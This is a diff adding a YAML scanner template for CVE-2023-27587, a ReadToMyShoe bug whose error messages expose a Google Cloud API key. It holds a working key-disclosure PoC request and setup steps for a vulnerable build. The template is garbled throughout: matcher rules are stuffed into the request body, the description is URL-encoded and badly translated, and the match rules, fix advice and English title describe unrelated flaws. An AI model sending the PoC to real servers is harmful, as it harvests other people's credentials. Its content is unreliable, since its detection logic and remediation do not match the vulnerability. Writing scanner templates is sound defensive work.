@@ -1,0 +1,154 @@
+Id:
+VulnIde: 'vuln-Tss-5599'
+Name: 'ReadtoMyShoe 安全漏洞(CVE-2023-27587)'
+CVEId: 'CVE-2023-27587'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/api/add-article-by-text'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {
+      "title":"Kernsicherheitstest",
+      "body":"Kernsicherheitstest"
+      }
+      matchers-condition: and
+      matchers:
+      - type: word
+      words:
+      - "Caused by:"
+      - "TTS request failed"
+      condition: and
+      - type: word
+      part: header
+      words:
+      - "text/plain"
+      - type: status
+      status:
+      - 500
+      - type: dsl
+      dsl:
+      - '!contains((body), ''https://texttospeech.googleapis.com/v1beta1/text:synthesize?key=REDACTED'')'
+      # CVE — 2023 — 27587—PoC
+      UTE-2023-27587的简单收件箱
+      ##什么是ReadToMyShoe？
+      ReadtoMyShoe（RTMS）是一个网络应用程序（rust、紫杉和axum），允许您上传文章（通过URL或直接粘贴）并稍后收听。
+      ##影响
+      如果添加文章时出现错误，网站会向用户显示错误消息。如果错误源于Google Cloud TTC请求，则它将包括请求的完整URL。请求URL包含Google Cloud API密钥。
+      # PoC
+      #设置ReadtoMyShoe容易受到攻击
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      secret
+      private key
+      BEGIN RSA
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-321'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ReadtoMyShoe 安全漏洞(CVE-2023-27587)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE — 2023 — 27587—PoC%3C/h1%3E
+  %3Cp%3EUTE-2023-27587的简单收件箱%3C/p%3E
+  %3Cp%3E##什么是ReadToMyShoe？%3Cbr%3E
+  ReadtoMyShoe（RTMS）是一个网络应用程序（rust、紫杉和axum），允许您上传文章（通过URL或直接粘贴）并稍后收听。%3C/p%3E
+  %3Cp%3E##影响%3C/p%3E
+  %3Cp%3E如果添加文章时出现错误，网站会向用户显示错误消息。如果错误源于Google Cloud TTC请求，则它将包括请求的完整URL。请求URL包含Google Cloud API密钥。%3C/p%3E
+  %3Ch1%3EPoC%3C/h1%3E
+  %3Cp%3E#设置ReadtoMyShoe容易受到攻击%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ git clone https://github.com/rozbb/readtomyshoe.git
+  $ cd readtomyshoe && git checkout v0.2.0
+  $ echo "GCP_KEY_LEAKED_TEST" > server/gcp_api.key
+  $ DOCKER_BUILDKIT=1 docker build -t readtomyshoe-vul .
+  $ docker run -p 9382:9382 readtomyshoe-vul
+  %3C/pre%3E
+  %3Cp%3E#利用%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E只有在GCP呼叫中发生错误时，该密钥才会暴露！*%3C/li%3E
+  %3C/ul%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecurl 'http://192.168.15.201:9382/api/add-article-by-text' -X POST \
+   -H 'Accept-Encoding: gzip, deflate' \
+   -H 'content-type: application/json' \
+   --data-raw '{"title":"Kernsicherheitstest","body":"Kernsicherheitstest"}'
+  %3C/pre%3E
+  %3Cp%3E#响应错误（暴露的api密钥）：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3ETTS failed: TTS request failed
+  Caused by:
+   HTTP status client error (400 Bad Request) for url (
+  
+  【判定依据】响应泄露密钥/敏感算法信息即判定。
+  【语料来源】xsssql（xsssql/aid-9715）
+Solution: |-
+  移除硬编码密钥，改用密钥管理服务；升级 JWT 等实现并校验算法白名单。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109715
+  https://github.com/sec-fx/CVE-2023-27587-PoC
+  https://github.com/rozbb/readtomyshoe.git
+  https://github.com/projectdiscovery/nuclei-templates/blob/main/cves/2023/CVE-2023-27587.yaml
+  https://github.com/projectdiscovery/nuclei-templates/blob/main/cves/2023/CVE-2023-27587.yaml%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ReadtoMyShoe 安全漏洞(CVE-2023-27587)
+    Description: |
+      【语料描述】ReadtoMyShoe 安全漏洞(CVE-2023-27587)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE — 2023 — 27587—PoC%3C/h1%3E
+      %3Cp%3EUTE-2023-27587的简单收件箱%3C/p%3E
+      %3Cp%3E##什么是ReadToMyShoe？%3Cbr%3E
+      ReadtoMyShoe（RTMS）是一个网络应用程序（rust、紫杉和axum），允许您上传文章（通过URL或直接粘贴）并稍后收听。%3C/p%3E
+      %3Cp%3E##影响%3C/p%3E
+      %3Cp%3E如果添加文章时出现错误，网站会向用户显示错误消息。如果错误源于Google Cloud TTC请求，则它将包括请求的完整URL。请求URL包含Google Cloud API密钥。%3C/p%3E
+      %3Ch1%3EPoC%3C/h1%3E
+      %3Cp%3E#设置ReadtoMyShoe容易受到攻击%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ git clone https://github.com/rozbb/readtomyshoe.git
+      $ cd readtomyshoe && git checkout v0.2.0
+      $ echo "GCP_KEY_LEAKED_TEST" > server/gcp_api.key
+      $ DOCKER_BUILDKIT=1 docker build -t readtomyshoe-vul .
+      $ docker run -p 9382:9382 readtomyshoe-vul
+      %3C/pre%3E
+      %3Cp%3E#利用%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E只有在GCP呼叫中发生错误时，该密钥才会暴露！*%3C/li%3E
+      %3C/ul%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecurl 'http://192.168.15.201:9382/api/add-article-by-text' -X POST \
+       -H 'Accept-Encoding: gzip, deflate' \
+       -H 'content-type: application/json' \
+       --data-raw '{"title":"Kernsicherheitstest","body":"Kernsicherheitstest"}'
+      %3C/pre%3E
+      %3Cp%3E#响应错误（暴露的api密钥）：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3ETTS failed: TTS request failed
+      Caused by:
+       HTTP status client error (400 Bad Request) for url (
+      
+      【判定依据】响应泄露密钥/敏感算法信息即判定。
+      【语料来源】xsssql（xsssql/aid-9715）
+    Solution: |
+      移除硬编码密钥，改用密钥管理服务；升级 JWT 等实现并校验算法白名单。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Hardcoded Cryptographic Key (xsssql aid-9715)
+    Description: |
+      [Corpus] Hardcoded Cryptographic Key in the component described by the article (aid-9715). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove hardcoded keys and use a key management service; upgrade JWT implementations and enforce algorithm allowlists.
+    AffectedProducts: ""
